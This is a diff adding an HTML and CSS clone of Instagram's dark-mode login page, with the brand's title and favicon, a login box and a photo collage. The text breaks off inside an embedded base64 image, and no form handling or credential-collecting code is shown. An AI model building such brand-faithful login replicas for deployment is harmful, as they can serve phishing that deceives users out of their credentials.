@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" type="image/png" href="https://www.instagram.com/static/images/ico/favicon-200.png/ab6eff595bb1.png">
+
+    <title>Instagram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #000;
+            color: #fff;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        .container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex: 1;
+            padding: 40px 20px;
+            gap: 60px;
+        }
+
+        .left-section {
+            position: relative;
+            width: 450px;
+            height: 550px;
+        }
+
+        .images-collage {
+            position: relative;
+            width: 100%;
+            height: 100%;
+        }
+
+        .photo {
+            position: absolute;
+            border-radius: 20px;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+
+        .photo img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .photo1 { width: 180px; height: 240px; top: 50px; left: 0; z-index: 3; transform: rotate(-5deg); }
+        .photo2 { width: 200px; height: 260px; top: 0; left: 120px; z-index: 4; }
+        .photo3 { width: 170px; height: 220px; top: 100px; right: 20px; z-index: 2; transform: rotate(8deg); }
+        .photo4 { width: 190px; height: 250px; bottom: 50px; left: 40px; z-index: 1; transform: rotate(-3deg); }
+        .photo5 { width: 160px; height: 200px; bottom: 20px; right: 40px; z-index: 3; transform: rotate(5deg); }
+
+        .reaction {
+            position: absolute;
+            background: white;
+            border-radius: 50px;
+            padding: 8px 15px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.3);
+            font-size: 24px;
+            z-index: 5;
+        }
+
+        .reaction1 { top: 60px; left: 160px; }
+        .reaction2 { top: 140px; left: 10px; font-size: 30px; }
+        .reaction3 { top: 180px; right: 10px; background: linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888); width: 50px; height: 50px; display: flex; align-items: center; justify-content: center; border-radius: 50%; }
+        .reaction4 { bottom: 180px; left: 80px; background: #25d366; color: white; width: 45px; height: 45px; display: flex; align-items: center; justify-content: center; border-radius: 50%; }
+        .reaction5 { bottom: 100px; right: 100px; padding: 6px 12px; }
+
+        .right-section {
+            width: 350px;
+        }
+
+        .logo {
+            font-family: 'Brush Script MT', cursive;
+            font-size: 52px;
+            text-align: center;
+            margin-bottom: 40px;
+            font-weight: 400;
+            letter-spacing: 1px;
+        }
+
+        .login-box {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        input {
+            background: #121212;
+            border: 1px solid #363636;
+            border-radius: 6px;
+            padding: 14px 12px;
+            color: #fff;
+            font-size: 12px;
+            outline: none;
+            transition: border 0.2s;
+        }
+
+        input::placeholder { color: #737373; }
+        input:focus { border-color: #555; }
+
+        .login-btn {
+            background: #4c8bf5;
+            border: none;
+            border-radius: 8px;
+            padding: 12px;
+            color: white;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: background 0.2s;
+        }
+
+        .login-btn:hover { background: #3578e5; }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            color: #737373;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        .divider::before, .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: #363636;
+        }
+
+        .divider::before { margin-right: 18px; }
+        .divider::after { margin-left: 18px; }
+
+        .facebook-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #4c8bf5;
+            font-size: 14px;
+            font-weight: 600;
+            text-decoration: none;
+            margin-bottom: 20px;
+        }
+
+        .forgot-password {
+            text-align: center;
+            color: #a8a8a8;
+            font-size: 12px;
+            text-decoration: none;
+            margin-bottom: 20px;
+            display: block;
+        }
+
+        .signup-text {
+            text-align: center;
+            color: #fff;
+            font-size: 14px;
+            margin-top: 30px;
+        }
+
+        .signup-text a {
+            color: #4c8bf5;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        footer {
+            padding: 30px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 15px;
+            color: #737373;
+            font-size: 12px;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 15px;
+        }
+
+        .footer-links a {
+            color: #737373;
+            text-decoration: none;
+        }
+
+        .footer-bottom {
+            display: flex;
+            gap: 20px;
+            align-items: center;
+        }
+
+        .language-selector {
+            background: transparent;
+            color: #737373;
+            border: none;
+            cursor: pointer;
+            font-size: 12px;
+        }
+
+        @media (max-width: 935px) {
+            .container { flex-direction: column; gap: 40px; }
+            .left-section { display: none; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+
+        <!-- LEFT SECTION (same as before) -->
+        <div class="left-section">
+            <div class="images-collage">
+                <div class="photo photo1"><img src="data:image/jpeg;base64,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